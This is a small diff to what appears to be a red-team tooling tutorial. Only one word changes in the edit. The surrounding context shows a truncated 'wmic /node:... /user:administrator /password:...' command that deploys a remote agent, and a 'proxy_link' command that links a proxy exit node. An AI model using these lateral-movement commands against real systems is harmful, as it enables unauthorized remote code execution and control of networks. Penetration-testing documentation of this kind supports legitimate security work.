@@ -67,7 +67,7 @@ Command: `shell wmic /node:172.16.45.175 /user:administrator /password:x.123456 
 
 <img src="http://i.imgur.com/8NeURu1.png" w-idth="760">
 
-After executing the above command, a new agent is deployed on the server and this agent is already connected to the proxy, but we need to link (sync) the exit node with the proxy to get the updated list of agents passing through the Proxy. We need to take this action every time that a new agent is connected to the Proxy.
+After executing the above command, a new agent is deployed on the server and this agent is now connected to the proxy, but we need to link (sync) the exit node with the proxy to get the updated list of agents passing through the Proxy. We need to take this action every time that a new agent is connected to the Proxy.
 
 Command: `proxy_link localhost 8080`
 
